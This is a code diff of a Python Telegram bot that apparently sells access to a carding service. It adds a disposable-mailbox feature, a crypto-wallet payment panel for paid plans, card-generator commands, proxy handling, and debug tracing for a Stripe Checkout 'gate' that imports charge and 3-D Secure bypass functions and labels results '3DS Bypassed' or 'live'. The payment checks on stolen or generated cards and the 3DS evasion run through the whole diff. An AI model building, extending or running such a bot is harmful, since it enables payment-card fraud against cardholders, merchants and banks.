+    return (
+        f"{ui_head('Fake Mail Message', E_STAR)}\n\n"
+        f"{ui_kv('To', email)}\n"
+        f"{ui_kv('UID', msg.get('uid') or '—')}\n"
+        f"{ui_kv('From', msg.get('from_email') or '—')}\n"
+        f"{ui_kv('Date', msg.get('date') or '—')}\n"
+        f"{ui_kv('Subject', msg.get('subject') or '—')}\n\n"
+        f"{body}"
+    )
+
+
+async def _fakemail_send_new(user_id: int, session: dict, msgs: list[dict], base_message, suppress_send: bool):
+    seen = _FAKEMAIL_SEEN.setdefault(user_id, set())
+    new_msgs = []
+    for m in msgs:
+        mid = int(m.get("uid") or 0)
+        if mid <= 0 or mid in seen:
+            continue
+        seen.add(mid)
+        new_msgs.append(m)
+    if suppress_send or not new_msgs:
+        return
+    email = str(session.get("email") or "")
+    for m in new_msgs:
+        mid = int(m.get("uid") or 0)
+        full = await _fakemail.fetch_message(session, mid) if mid > 0 else None
+        src = full if isinstance(full, dict) else m
+        path = ""
+        try:
+            fd, path = tempfile.mkstemp(suffix=".html", prefix="fakemail_")
+            with os.fdopen(fd, "w", encoding="utf-8") as f:
+                f.write(_fakemail.build_message_page(email, src))
+            caption = (
+                f"{ui_head('Fake Mail', E_STAR)}\n\n"
+                f"{ui_kv('Subject', str(src.get('subject') or 'No subject'), mono=False)}"
+            )
+            with open(path, "rb") as doc:
+                await base_message.bot.send_document(
+                    base_message.chat.id, doc, caption=caption, parse_mode="HTML",
                 )
-            except Exception:
-                logger.exception("mb3: failed to send %s file", fname)
+        except Exception:
+            logger.debug("fakemail new-message send failed", exc_info=True)
+        finally:
+            if path:
+                try:
+                    os.remove(path)
+                except Exception:
+                    pass
 
-        await _send_file("Braintree $5 Hits", E_MSH_CHARGED, "b3_hits", hit_rows)
-        await _send_file("All Braintree $5 Results", E_MSH_FULL, "b3_all", rows)
+
+async def fakemail_handler(message: types.Message):
+    if not await _require_plan(message):
+        return
+    if not message.from_user:
+        return
+    user_id = message.from_user.id
+    parts = (message.text or "").split(maxsplit=1)
+    session = _FAKEMAIL_SESSIONS.get(user_id)
+    if len(parts) == 2:
+        if not session:
+            await message.reply(
+                f"{ui_head('Fake Mail', E_FAIL)}\n\n{ui_note('No active mailbox. Use /fakemail first')}",
+                parse_mode="HTML",
+            )
+            return
+        try:
+            mid = int(parts[1].strip())
+        except ValueError:
+            await message.reply(
+                f"{ui_head('Fake Mail', E_FAIL)}\n\n{ui_note('Invalid UID')}",
+                parse_mode="HTML",
+            )
+            return
+        msg = await _fakemail.fetch_message(session, mid)
+        if not msg:
+            await message.reply(
+                f"{ui_head('Fake Mail', E_FAIL)}\n\n{ui_note('Could not load that message')}",
+                parse_mode="HTML",
+            )
+            return
+        await message.reply(
+            _fakemail_message_html(str(session.get("email") or ""), msg),
+            parse_mode="HTML",
+        )
+        return
+
+    created_now = False
+    if not session:
+        session = await _fakemail.generate_mailbox()
+        if not session:
+            rem = _fakemail.gen_rate_limit_remaining()
+            msg = (f"Provider rate-limit hit. Try again in {rem}s." if rem > 0
+                   else "Could not generate mail address. Try again.")
+            await message.reply(
+                f"{ui_head('Fake Mail', E_WARN)}\n\n{ui_note(msg)}",
+                parse_mode="HTML",
+            )
+            return
+        _FAKEMAIL_SESSIONS[user_id] = session
+        _FAKEMAIL_SEEN[user_id] = set()
+        created_now = True
+
+    msgs = await _fakemail.fetch_messages(session)
+    inbox_msg = await message.reply(
+        _fakemail_inbox_html(str(session.get("email") or ""), msgs, created_now),
+        parse_mode="HTML",
+        reply_markup=_fakemail_markup(),
+    )
+    await _fakemail_send_new(user_id, session, msgs, inbox_msg, suppress_send=created_now)
+
+
+async def fakemail_refresh_callback(callback_query: types.CallbackQuery):
+    if not await _callback_has_plan(callback_query):
+        await callback_query.answer("Access denied", show_alert=True)
+        return
+    user_id = callback_query.from_user.id
+    session = _FAKEMAIL_SESSIONS.get(user_id)
+    created_now = False
+    if not session:
+        session = await _fakemail.generate_mailbox()
+        if not session:
+            rem = _fakemail.gen_rate_limit_remaining()
+            await callback_query.answer(
+                f"Rate-limit. Try in {rem}s" if rem > 0 else "Failed to get email",
+                show_alert=True,
+            )
+            return
+        _FAKEMAIL_SESSIONS[user_id] = session
+        _FAKEMAIL_SEEN[user_id] = set()
+        created_now = True
+    msgs = await _fakemail.fetch_messages(session)
+    try:
+        await callback_query.message.edit_text(
+            _fakemail_inbox_html(str(session.get("email") or ""), msgs, created_now),
+            parse_mode="HTML",
+            reply_markup=_fakemail_markup(),
+        )
+    except Exception:
+        pass
+    await callback_query.answer("Refreshed")
+    await _fakemail_send_new(user_id, session, msgs, callback_query.message, suppress_send=False)
+
+
+async def fakemail_new_callback(callback_query: types.CallbackQuery):
+    if not await _callback_has_plan(callback_query):
+        await callback_query.answer("Access denied", show_alert=True)
+        return
+    user_id = callback_query.from_user.id
+    session = await _fakemail.generate_mailbox()
+    if not session:
+        rem = _fakemail.gen_rate_limit_remaining()
+        await callback_query.answer(
+            f"New mail rate-limited. {rem}s" if rem > 0 else "Failed to generate email",
+            show_alert=True,
+        )
+        return
+    _FAKEMAIL_SESSIONS[user_id] = session
+    _FAKEMAIL_SEEN[user_id] = set()
+    msgs = await _fakemail.fetch_messages(session)
+    try:
+        await callback_query.message.edit_text(
+            _fakemail_inbox_html(str(session.get("email") or ""), msgs, True),
+            parse_mode="HTML",
+            reply_markup=_fakemail_markup(),
+        )
+    except Exception:
+        pass
+    await callback_query.answer("New mail set")
+    await _fakemail_send_new(user_id, session, msgs, callback_query.message, suppress_send=True)
+
+
+async def fakemail_exit_callback(callback_query: types.CallbackQuery):
+    try:
+        await callback_query.message.delete()
+    except Exception:
+        pass
+    await callback_query.answer("Closed")
+
+
+# ── Payment methods / wallet owner panel ─────────────────────────────────────
+
+_PAYMENT_METHODS = [
+    ("usdt_trc20", "𝗨𝗦𝗗𝗧 𝗧𝗥𝗖20"),
+    ("usdt_bep20", "𝗨𝗦𝗗𝗧 𝗕𝗘𝗣20"),
+    ("btc", "𝗕𝗧𝗖"),
+    ("ltc", "𝗟𝗧𝗖"),
+]
+
+
+def _payment_method_enabled(settings: dict, key: str) -> bool:
+    pm = settings.get("payment_methods")
+    if isinstance(pm, dict) and key in pm:
+        return bool(pm.get(key))
+    return bool((settings.get("wallets") or {}).get(key))
+
+
+def _enabled_wallet_display(settings: dict) -> str:
+    wallets = settings.get("wallets") or {}
+    lines = []
+    for key, label in _PAYMENT_METHODS:
+        addr = str(wallets.get(key) or "").strip()
+        if addr and _payment_method_enabled(settings, key):
+            lines.append(f"<b>{label}</b>\n<code>{html.escape(addr)}</code>")
+    return "\n\n".join(lines) if lines else "No wallets set — contact owner"
+
+
+def _payment_panel_text(settings: dict) -> str:
+    wallets = settings.get("wallets") or {}
+    lines = []
+    for key, label in _PAYMENT_METHODS:
+        enabled = _payment_method_enabled(settings, key)
+        addr = str(wallets.get(key) or "").strip()
+        state = f"{E_OK} ON" if enabled else f"{E_FAIL} OFF"
+        lines.append(
+            f"{ui_kv(label, state, mono=False)}\n"
+            f"{ui_kv('Address', addr or 'not set')}"
+        )
+    return (
+        f"{ui_head('Payment Methods', E_STAR)}\n\n"
+        + "\n\n".join(lines)
+        + f"\n\n{ui_note('Tap a method to toggle or set its wallet address')}"
+    )
+
+
+def _payment_panel_markup(settings: dict) -> dict:
+    rows = []
+    for key, label in _PAYMENT_METHODS:
+        enabled = _payment_method_enabled(settings, key)
+        rows.append([
+            {
+                "text": f"{label} {'ON' if enabled else 'OFF'}",
+                "callback_data": f"paypanel:toggle:{key}",
+                "style": "success" if enabled else "danger",
+                "icon_custom_emoji_id": ("5260726538302660868" if enabled
+                                          else "5260342697075416641"),
+            },
+            {
+                "text": "𝗦𝗲𝘁 𝗪𝗮𝗹𝗹𝗲𝘁",
+                "callback_data": f"paypanel:set:{key}",
+                "style": "primary",
+                "icon_custom_emoji_id": "5447611706496808621",
+            },
+        ])
+    rows.append([{
+        "text": "𝗕𝗮𝗰𝗸",
+        "callback_data": "owner_panel",
+        "style": "success",
+        "icon_custom_emoji_id": "5445408306669582934",
+    }])
+    return {"inline_keyboard": rows}
+
+
+async def paymethods_handler(message: types.Message):
+    if not _is_owner(message.from_user.id):
+        return
+    settings = await asyncio.to_thread(get_settings)
+    await message.reply(
+        _payment_panel_text(settings), parse_mode="HTML",
+        reply_markup=_payment_panel_markup(settings),
+    )
+
+
+async def callback_paypanel(call: types.CallbackQuery, state: FSMContext):
+    if not _is_owner(call.from_user.id):
+        await call.answer("Not authorized", show_alert=True)
+        return
+    data = call.data or ""
+    parts = data.split(":")
+    if len(parts) < 2 or parts[1] == "main":
+        settings = await asyncio.to_thread(get_settings)
+        await call.message.edit_text(
+            _payment_panel_text(settings), parse_mode="HTML",
+            reply_markup=_payment_panel_markup(settings),
+        )
+        await call.answer()
+        return
+    action = parts[1]
+    key = parts[2] if len(parts) > 2 else ""
+    valid_keys = {k for k, _ in _PAYMENT_METHODS}
+    if key not in valid_keys:
+        await call.answer("Unknown method", show_alert=True)
+        return
+    if action == "toggle":
+        settings = await asyncio.to_thread(get_settings)
+        current = _payment_method_enabled(settings, key)
+        pm = dict(settings.get("payment_methods") or {})
+        pm[key] = not current
+        await asyncio.to_thread(set_setting, "payment_methods", pm)
+        settings = await asyncio.to_thread(get_settings)
+        await call.message.edit_text(
+            _payment_panel_text(settings), parse_mode="HTML",
+            reply_markup=_payment_panel_markup(settings),
+        )
+        await call.answer("Updated")
+        return
+    if action == "set":
+        await state.set_state(PaymentStates.waiting_address)
+        await state.update_data(pay_key=key)
+        label = dict(_PAYMENT_METHODS).get(key, key)
+        await call.message.edit_text(
+            f"{ui_head('Set Wallet', E_BOLT)}\n\n"
+            f"{ui_kv('Method', label, mono=False)}\n\n"
+            f"{ui_note('Send the wallet address or /cancel')}",
+            parse_mode="HTML",
+        )
+        await call.answer()
+        return
+    await call.answer()
+
+
+async def payment_address_handler(message: types.Message, state: FSMContext):
+    if not _is_owner(message.from_user.id):
+        await state.finish()
+        return
+    text = (message.text or "").strip()
+    if text.startswith("/"):
+        await state.finish()
+        await message.reply(
+            f"{ui_head('Cancelled', E_WARN)}\n\n{ui_note('No changes saved')}",
+            parse_mode="HTML",
+        )
+        return
+    if not text or len(text) > 256 or any(ch.isspace() for ch in text):
+        await message.reply(
+            f"{ui_head('Invalid Address', E_FAIL)}\n\n{ui_note('Send a single wallet address or /cancel')}",
+            parse_mode="HTML",
+        )
+        return
+    data = await state.get_data()
+    key = str(data.get("pay_key") or "")
+    if key not in {k for k, _ in _PAYMENT_METHODS}:
+        await state.finish()
+        return
+    settings = await asyncio.to_thread(get_settings)
+    wallets = dict(settings.get("wallets") or {})
+    wallets[key] = text
+    await asyncio.to_thread(set_setting, "wallets", wallets)
+    pm = dict(settings.get("payment_methods") or {})
+    pm.setdefault(key, True)
+    await asyncio.to_thread(set_setting, "payment_methods", pm)
+    await state.finish()
+    settings = await asyncio.to_thread(get_settings)
+    label = dict(_PAYMENT_METHODS).get(key, key)
+    await message.reply(
+        f"{ui_head('Wallet Saved', E_OK)}\n\n"
+        f"{ui_kv('Method', label, mono=False)}\n"
+        f"{ui_kv('Address', text)}\n\n"
+        + _payment_panel_text(settings),
+        parse_mode="HTML",
+        reply_markup=_payment_panel_markup(settings),
+    )
 
 
 # ── Feedback (/f) ─────────────────────────────────────────────────────────
@@ -5775,14 +5718,7 @@ async def callback_buy_plan(call: types.CallbackQuery, state: FSMContext):
 
     await call.answer(f"${price} · {tries} tries", show_alert=False)
     settings = get_settings()
-    wallets = settings.get("wallets", {})
-    wallet_lines = []
-    method_labels = {"usdt_trc20": "𝗨𝗦𝗗𝗧 𝗧𝗥𝗖20", "usdt_bep20": "𝗨𝗦𝗗𝗧 𝗕𝗘𝗣20", "btc": "𝗕𝗧𝗖", "ltc": "𝗟𝗧𝗖"}
-    for mkey, label in method_labels.items():
-        addr = wallets.get(mkey, "")
-        if addr:
-            wallet_lines.append(f"<b>{label}</b>\n<code>{html.escape(addr)}</code>")
-    wallet_display = "\n\n".join(wallet_lines) if wallet_lines else "No wallets set — contact owner"
+    wallet_display = _enabled_wallet_display(settings)
     plan_label = f"${price} · {tries} tries"
 
     text = (
@@ -6015,6 +5951,7 @@ async def callback_owner_panel(call: types.CallbackQuery):
         f'{ui_cmd("/free on|off", "no-plan mode for everyone")}\n\n'
         f'{ui_section("𝗣𝗿𝗼𝘅𝘆", E_GEAR)}\n'
         f'{ui_cmd("/sys_proxy", "system proxy")}\n'
+        f'{ui_cmd("/paymethods", "payment methods / wallets")}\n'
         f'{ui_cmd("/spoiler", "toggle spoiler")}'
     )
     owner_kb = {"inline_keyboard": [
@@ -6037,6 +5974,12 @@ async def callback_owner_panel(call: types.CallbackQuery):
                 "text": "𝗘𝗱𝗶𝘁 𝗣𝗹𝗮𝗻𝘀",
                 "callback_data": f"{PE}main",
                 "icon_custom_emoji_id": "5373346752671804066",
+                "style": "primary",
+            },
+            {
+                "text": "𝗣𝗮𝘆𝗺𝗲𝗻𝘁𝘀",
+                "callback_data": "paypanel:main",
+                "icon_custom_emoji_id": "5447611706496808621",
                 "style": "primary",
             },
         ],
@@ -6110,6 +6053,12 @@ async def callback_botctl_toggle(call: types.CallbackQuery):
                 "text": "𝗘𝗱𝗶𝘁 𝗣𝗹𝗮𝗻𝘀",
                 "callback_data": f"{PE}main",
                 "icon_custom_emoji_id": "5373346752671804066",
+                "style": "primary",
+            },
+            {
+                "text": "𝗣𝗮𝘆𝗺𝗲𝗻𝘁𝘀",
+                "callback_data": "paypanel:main",
+                "icon_custom_emoji_id": "5447611706496808621",
                 "style": "primary",
             },
         ],
@@ -6613,7 +6562,8 @@ async def free_handler(message: types.Message):
     if arg == "on":
         await message.reply(
             f'{ui_head("𝗙𝗥𝗘𝗘 𝗠𝗢𝗗𝗘 𝗢𝗡", E_LIGHTNING)}\n\n'
-            f'{ui_note("Every gate and tool is now open to everyone — no plan needed")}',
+            f'{ui_note("Every gate and tool is now open to everyone — no plan needed")}\n'
+            f'{ui_kv("Max concurrency", _FREE_MODE_MAX_WORKERS)}',
             parse_mode="HTML",
         )
     else:
@@ -8073,7 +8023,7 @@ async def _send_file_result(
     caption_html: str,
     prefix: str = "result",
 ):
-    fname = f"@NullPiebot_{prefix}.txt"
+    fname = f"@JsxChkBot_{prefix}.txt"
     path = os.path.join(tempfile.gettempdir(), fname)
     try:
         with open(path, "w", encoding="utf-8") as f:
@@ -8197,7 +8147,7 @@ async def split_handler(message: types.Message):
                 ],
                 footer_label="𝗦𝗽𝗹𝗶𝘁 𝗯𝘆",
             )
-            fname = f"@NullPiebot_part{idx}.txt"
+            fname = f"@JsxChkBot_part{idx}.txt"
             path = os.path.join(tempfile.gettempdir(), fname)
             try:
                 with open(path, "w", encoding="utf-8") as f:
@@ -8505,6 +8455,11 @@ async def fbank_handler(message: types.Message):
 
 import co as _co  # E:\src\co.py — grab_session / charge / bypass_3ds_co / poll_pi_status
 
+# /co diagnostics: each run writes a trace log + raw step dumps for that user,
+# and the single-card result carries a compact ACS/gate hint on failure.
+_CO_DIR = os.path.dirname(os.path.abspath(__file__))
+_co._DEBUG = True
+
 _CO_TITLE = f'<b>𝗚𝗮𝘁𝗲𝘄𝗮𝘆</b> {E_BOLT} <b>𝗦𝘁𝗿𝗶𝗽𝗲 𝗖𝗵𝗲𝗰𝗸𝗼𝘂𝘁</b>'
 MAX_CO_CARDS = 10
 
@@ -8544,6 +8499,44 @@ def _co_bin_line(info):
     bank = info.get("bank", "Unknown")
     country = info.get("country", "Unknown")
     return f"{brand} {ctype} {level} — {bank} [{country}]"
+
+
+def _co_trace_hint(log_path: str) -> str:
+    """One-line summary of the last co.py chain (ACS / walk / validate / gate / complete)."""
+    try:
+        with open(log_path, "r", encoding="utf-8", errors="ignore") as f:
+            lines = f.readlines()[-500:]
+    except Exception:
+        return ""
+    acs = walk = val = gate = complete = ""
+    for ln in lines:
+        m = re.search(r"walk\.start acs='https?://([^'/]+)", ln)
+        if m:
+            acs = m.group(1)
+        m = re.search(r"walk\.done outcome='([^']+)' via='([^']+)'", ln)
+        if m:
+            walk = f"{m.group(1)}({m.group(2)})"
+        m = re.search(r"acs_validate\.answer status=(\d+) state='([^']*)' cres=(\w+)", ln)
+        if m:
+            val = f"{m.group(2) or m.group(1)}(cres={m.group(3)})"
+        m = re.search(r"finish\.(gate_cancel_link|gate_cancel|gate_submit|reuse_answer|real_first|forged|skip_acs)", ln)
+        if m:
+            gate = m.group(1)
+        m = re.search(r"challenge_complete\.answer status=(\d+) state='?([^'\s]*)", ln)
+        if m:
+            complete = m.group(2) or m.group(1)
+    parts = []
+    if acs:
+        parts.append(f"acs={acs}")
+    if walk:
+        parts.append(f"walk={walk}")
+    if val:
+        parts.append(f"validate={val}")
+    if gate:
+        parts.append(f"gate={gate}")
+    if complete:
+        parts.append(f"complete={complete}")
+    return " · ".join(parts)
 
 
 async def co_handler(message: types.Message):
@@ -8610,6 +8603,21 @@ async def co_handler(message: types.Message):
 
 async def _co_run_checks(message: types.Message, url: str, cards: list[str], truncated: bool = False):
     uid = message.from_user.id
+    # Per-user trace: overwritten at the start of each /co run (co.py reads the
+    # globals live on every _dbg / _dump call).
+    dbg_path = os.path.join(_CO_DIR, f"co_debug_{uid}.log")
+    try:
+        _co._DEBUG = True
+        _co._DEBUG_LOG = dbg_path
+        with open(dbg_path, "w", encoding="utf-8"):
+            pass
+        _co._DUMP = True
+        _co._DUMP_DIR = os.path.join(_CO_DIR, f"co_dump_{uid}")
+        _co._DUMP_N[0] = 0
+        import shutil
+        shutil.rmtree(_co._DUMP_DIR, ignore_errors=True)
+    except Exception:
+        pass
     proxy_raws = await _proxy_candidates_raw_async(uid)
     proxy_urls = [format_proxy(p) for p in proxy_raws if format_proxy(p)]
     proxy = proxy_urls[0] if proxy_urls else None
@@ -8863,6 +8871,10 @@ async def _co_run_checks(message: types.Message, url: str, cards: list[str], tru
             f"𝟯𝗗𝗦 𝗕𝘆𝗽𝗮𝘀𝘀𝗲𝗱 · <code>{bypass_str}</code>\n\n"
             f"<i>{html.escape(str(merchant))} · {amt_str} · {r['time']}s · {uname}</i>"
         )
+        if r["status"] not in ("charge", "live"):
+            hint = _co_trace_hint(dbg_path)
+            if hint:
+                text += f"\n\n𝗧𝗿𝗮𝗰𝗲 · <code>{html.escape(hint)}</code>"
     else:
         dead = sum(1 for r in results if r["status"] in ("dead", "timeout"))
         icon = E_OK if hit_count else E_FAIL
@@ -8977,6 +8989,8 @@ class ResilientBot(Bot):
 # validate_token=False so the module still imports with BOT_TOKEN unset (the LB
 # imports main; a missing token then fails at the first API call, not at import).
 bot = ResilientBot(token=BOT_TOKEN, connections_limit=500, validate_token=False)
+install_polling_safety(bot)
+install_send_throttle(bot)
 storage = MemoryStorage()
 dp = Dispatcher(bot, storage=storage)
 
@@ -9003,6 +9017,15 @@ dp.register_message_handler(auto_forward_card_file, content_types=["document"])
 dp.register_message_handler(exp_qty_message_handler, state=ExpStates.waiting_qty, content_types=["text"])
 
 dp.register_message_handler(start_handler, commands=["start"])
+dp.register_message_handler(id_handler, commands=["id"])
+dp.register_message_handler(info_handler, commands=["info"])
+dp.register_message_handler(gen_handler, commands=["gen"])
+dp.register_message_handler(genx_handler, commands=["genx"])
+dp.register_message_handler(rand_handler, commands=["rand"])
+dp.register_message_handler(randplus_handler, commands=["randplus"])
+dp.register_message_handler(fakemail_handler, commands=["fakemail"])
+dp.register_message_handler(paymethods_handler, commands=["paymethods"])
+dp.register_message_handler(payment_address_handler, state=PaymentStates.waiting_address, content_types=["text"])
 dp.register_message_handler(proxy_handler, commands=["proxy"])
 dp.register_message_handler(setproxy_handler, commands=["setproxy"])
 dp.register_message_handler(chkproxy_handler, commands=["chkproxy"])
@@ -9025,14 +9048,9 @@ dp.register_message_handler(import_handler, commands=["import"])
 dp.register_message_handler(spoiler_handler, commands=["spoiler"])
 dp.register_message_handler(sh_handler, commands=["sh"])
 dp.register_message_handler(msh_handler, commands=["msh"])
-dp.register_message_handler(addsk_handler, commands=["addsk"])
-dp.register_message_handler(sk_handler, commands=["sk"])
-dp.register_message_handler(sktxt_handler, commands=["sktxt"])
 dp.register_message_handler(st_handler, commands=["st"])
 dp.register_message_handler(mst_handler, commands=["mst"])
 dp.register_message_handler(co_handler, commands=["co"])
-dp.register_message_handler(b3_handler, commands=["b3"])
-dp.register_message_handler(mb3_handler, commands=["mb3"])
 dp.register_message_handler(clean_handler, commands=["clean"])
 dp.register_message_handler(split_handler, commands=["split"])
 dp.register_message_handler(fbin_handler, commands=["fbin"])
@@ -9063,6 +9081,8 @@ dp.register_callback_query_handler(msh_stop_callback, lambda c: c.data and c.dat
 dp.register_callback_query_handler(msh_recheck_callback, lambda c: c.data and c.data.startswith("msh_recheck:"), state="*")
 dp.register_callback_query_handler(fb_callback, lambda c: c.data and c.data.startswith("fb:"), state="*")
 dp.register_callback_query_handler(callback_tools, lambda c: c.data == "joined_tools")
+dp.register_callback_query_handler(callback_gates_auth, lambda c: c.data == "gates:auth", state="*")
+dp.register_callback_query_handler(callback_gates_charge, lambda c: c.data == "gates:charge", state="*")
 dp.register_callback_query_handler(callback_tools_menu, lambda c: c.data == "joined_tools_menu")
 dp.register_callback_query_handler(callback_account, lambda c: c.data == "joined_account")
 dp.register_callback_query_handler(callback_back, lambda c: c.data == "joined_back")
@@ -9072,6 +9092,18 @@ dp.register_callback_query_handler(callback_botctl_toggle, lambda c: c.data == "
 dp.register_callback_query_handler(callback_botctl_restart, lambda c: c.data == "botctl:restart", state="*")
 dp.register_callback_query_handler(callback_planedit, lambda c: c.data and c.data.startswith(PE), state="*")
 dp.register_callback_query_handler(usersp_page_callback, lambda c: c.data and c.data.startswith("usersp:"))
+dp.register_callback_query_handler(gen_regen_callback, lambda c: c.data == "gen_regen", state="*")
+dp.register_callback_query_handler(gen_exit_callback, lambda c: c.data == "gen_exit", state="*")
+dp.register_callback_query_handler(genx_regen_callback, lambda c: c.data == "genx_regen", state="*")
+dp.register_callback_query_handler(genx_exit_callback, lambda c: c.data == "genx_exit", state="*")
+dp.register_callback_query_handler(rand_regen_callback, lambda c: c.data and c.data.startswith("rand_regen:"), state="*")
+dp.register_callback_query_handler(rand_exit_callback, lambda c: c.data == "rand_exit", state="*")
+dp.register_callback_query_handler(randplus_regen_callback, lambda c: c.data and c.data.startswith("randplus_regen:"), state="*")
+dp.register_callback_query_handler(randplus_exit_callback, lambda c: c.data == "randplus_exit", state="*")
+dp.register_callback_query_handler(fakemail_refresh_callback, lambda c: c.data == "fakemail:refresh", state="*")
+dp.register_callback_query_handler(fakemail_new_callback, lambda c: c.data == "fakemail:new", state="*")
+dp.register_callback_query_handler(fakemail_exit_callback, lambda c: c.data == "fakemail:exit", state="*")
+dp.register_callback_query_handler(callback_paypanel, lambda c: c.data and c.data.startswith("paypanel:"), state="*")
 
 async def _on_startup(_dp):
     # Runs inside the actual polling loop, so this binds the big worker pool to
@@ -9099,6 +9131,7 @@ async def _on_startup(_dp):
         len(SHOPIFY_ENGINES.endpoints),
         __import__("loadbalancer.engine_pool", fromlist=["HEALTH_POLL_INTERVAL"]).HEALTH_POLL_INTERVAL,
     )
+    start_expiry_checker(bot)
     # Scheduled pinned DB backup (2h cycle) — only when a target group is set.
     if _DB_EXPORT_GROUP_ID:
         asyncio.get_event_loop().create_task(_db_export_loop())
